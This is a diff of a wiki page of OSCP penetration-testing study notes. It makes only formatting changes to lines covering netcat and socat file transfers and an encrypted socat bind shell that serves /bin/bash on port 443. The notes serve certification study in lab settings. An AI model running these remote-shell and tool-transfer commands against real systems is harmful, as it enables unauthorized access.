@@ -51,7 +51,7 @@ Welcome to the oscp wiki!
 `listening on [any] 4444 ... `
 
 `locate wget.exe  `\
-`/usr/share/windows-resources/binaries/wget.exe `
+`/usr/share/windows-resources/binaries/wget.exe `\
 
 `nc -nv 10.11.0.22 4444 < /usr/share/windows-resources/binaries/wget.exe `\
 `(UNKNOWN) [10.11.0.22] 4444 (?) open`
@@ -80,6 +80,7 @@ Welcome to the oscp wiki!
 
 
 4.2.2 Socat File Transfers  
+
 - Child process created 
 - Connection made to listener 
 - Filename to transfer 
@@ -109,8 +110,8 @@ Welcome to the oscp wiki!
 
 - Output is .pem file 
 
-`openssl req -newkey rsa:2048 -nodes -keyout bind_shell.key -x509 -days 362 -out bind_shell.crt `\
 
+`openssl req -newkey rsa:2048 -nodes -keyout bind_shell.key -x509 -days 362 -out bind_shell.crt `\
 `sudo socat OPENSSL-LISTEN:443,cert=bind_shell.pem,verify=0,fork EXEC:/bin/bash`
 
 
